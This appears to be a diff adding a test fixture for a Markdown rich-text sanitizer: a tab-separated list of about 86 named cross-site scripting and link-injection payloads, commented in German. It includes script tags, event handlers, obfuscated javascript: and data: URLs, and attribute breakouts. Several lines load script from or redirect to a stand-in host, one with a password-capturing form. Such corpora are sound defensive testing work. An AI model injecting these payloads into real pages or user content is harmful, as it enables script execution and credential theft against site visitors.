@@ -1,0 +1,90 @@
+# Angriffssammlung für RichText (S1-2a, Spec 7.6).
+# Je Zeile: Name<TAB>Markdown. Zeilen mit # am Anfang sind Kommentare.
+# Im Markdown steht \n für einen Zeilenumbruch, \t für einen Tabulator, \\ für einen Rückstrich, \uXXXX für ein Zeichen.
+script block	<script>alert(1)</script>
+script inline	Text <script>alert(1)</script> Text
+script upper case	<SCRIPT SRC=//evil.example/x.js></SCRIPT>
+unclosed script	<script src=https://evil.example/x.js
+nested script	<scr<script>ipt>alert(1)</scr</script>ipt>
+svg onload	<svg onload=alert(1)>
+svg slash	<svg/onload=alert(1)//
+svg script	<svg><script>alert(1)</script></svg>
+math namespace	<math><mtext><table><mglyph><style><img src=x onerror=alert(1)></style></mglyph></table></mtext></math>
+img onerror	<img src=x onerror=alert(1)>
+iframe	<iframe src="javascript:alert(1)"></iframe>
+iframe srcdoc	<iframe srcdoc="<script>alert(1)</script>"></iframe>
+style element	<style>*{background:url(https://evil.example)}</style>
+style attribute	<p style="position:fixed;inset:0">x</p>
+event handler	<a href="https://a.example" onclick="alert(1)">x</a>
+form	<form action="https://evil.example"><input name="password"><button>ok</button></form>
+meta refresh	<meta http-equiv="refresh" content="0;url=https://evil.example">
+base	<base href="https://evil.example/">
+object and embed	<object data="x.swf"></object><embed src="x.swf">
+comment breakout	<!--><img src=x onerror=alert(1)>-->
+cdata	<![CDATA[<script>alert(1)</script>]]>
+processing instruction	<?xml version="1.0"?><script>alert(1)</script>
+textarea rcdata	<textarea></textarea><img src=x onerror=alert(1)></textarea>
+template	<template><script>alert(1)</script></template>
+entity encoded tag	&lt;script&gt;alert(1)&lt;/script&gt;
+numeric entity tag	&#60;script&#62;alert(1)&#60;/script&#62;
+double encoded tag	&amp;lt;script&amp;gt;alert(1)
+nul in tag	<scr\u0000ipt>alert(1)</script>
+javascript link	[x](javascript:alert(1))
+javascript upper case	[x](JAVASCRIPT:alert(1))
+javascript mixed case	[x](JaVaScRiPt:alert(1))
+javascript tab in angle brackets	[x](<java\tscript:alert(1)>)
+javascript leading spaces	[x](<   javascript:alert(1)>)
+javascript line break	[x](java\nscript:alert(1))
+javascript line break as entity	[x](java&#10;script:alert(1))
+javascript carriage return as entity	[x](java&#13;script:alert(1))
+javascript tab as entity	[x](java&#9;script:alert(1))
+javascript tab as named entity	[x](java&Tab;script:alert(1))
+javascript colon as entity	[x](javascript&colon;alert(1))
+javascript hex entities	[x](&#x6A;&#x61;&#x76;&#x61;&#x73;&#x63;&#x72;&#x69;&#x70;&#x74;&#x3A;alert(1))
+javascript control character	[x](&#1;javascript:alert(1))
+javascript escaped colon	[x](javascript\:alert(1))
+javascript percent colon	[x](javascript%3Aalert(1))
+javascript with http in comment	[x](javascript://https://a.example/%0Aalert(1))
+data link	[x](data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==)
+data upper case	[x](DATA:text/html,<script>alert(1)</script>)
+vbscript link	[x](vbscript:msgbox(1))
+file link	[x](file:///etc/passwd)
+blob link	[x](blob:https://a.example/1)
+ftp link	[x](ftp://a.example/)
+relative link	[x](/logout)
+protocol relative link	[x](//evil.example/)
+backslash relative link	[x](/\\\\evil.example/)
+http without slashes	[x](https:evil.example)
+autolink javascript	<javascript:alert(1)>
+autolink data	<data:text/html,alert(1)>
+autolink vbscript	<vbscript:msgbox(1)>
+autolink with quote	<https://a.example/"onmouseover="alert(1)>
+reference link javascript	[x][r]\n\n[r]: javascript:alert(1)
+reference link angle brackets	[r]\n\n[r]: <javascript:alert(1)>
+reference link data	[r][]\n\n[r]: data:text/html,x "t"
+reference title breakout	[r]\n\n[r]: https://a.example (" onmouseover="alert(1))
+link title breakout	[x](https://a.example '" onmouseover="alert(1)')
+link title tag breakout	[x](https://a.example '"><script>alert(1)</script>')
+link target breakout	[x](<https://a.example/" onmouseover="alert(1)>)
+link target tag breakout	[x](<https://a.example/"&gt;&lt;script&gt;alert(1)>)
+link text with html	[<img src=x onerror=alert(1)>](https://a.example)
+image	![x](https://evil.example/pixel.png)
+image javascript	![x](javascript:alert(1))
+image alt breakout	![" onerror="alert(1)](x)
+image in link	[![x](https://evil.example/p.png)](javascript:alert(1))
+code block info breakout	```"><script>alert(1)</script>\ncode\n```
+code block info attribute	~~~ x"onmouseover="alert(1)\ncode\n~~~
+code block info entity	```&quot;&gt;&lt;script&gt;alert(1)\ncode\n```
+code block content breakout	```\n</code></pre><script>alert(1)</script>\n```
+indented code breakout	    </code></pre><script>alert(1)</script>
+inline code breakout	`</code><img src=x onerror=alert(1)>`
+table cell	|a|\n|-|\n|<img src=x onerror=alert(1)>|
+table cell link	|a|\n|-|\n|[x](javascript:alert(1))|
+heading	# <svg onload=alert(1)>
+quote	> <script>\n> alert(1)\n> </script>
+list item	- <iframe src=javascript:alert(1)>
+strikethrough	~~<script>alert(1)</script>~~
+html in emphasis	**<b onmouseover=alert(1)>x</b>**
+unicode line separator	[x](java\u2028script:alert(1))
+fullwidth less-than	\uFF1Cscript\uFF1Ealert(1)\uFF1C/script\uFF1E
+template expression	{{constructor.constructor("alert(1)")()}}
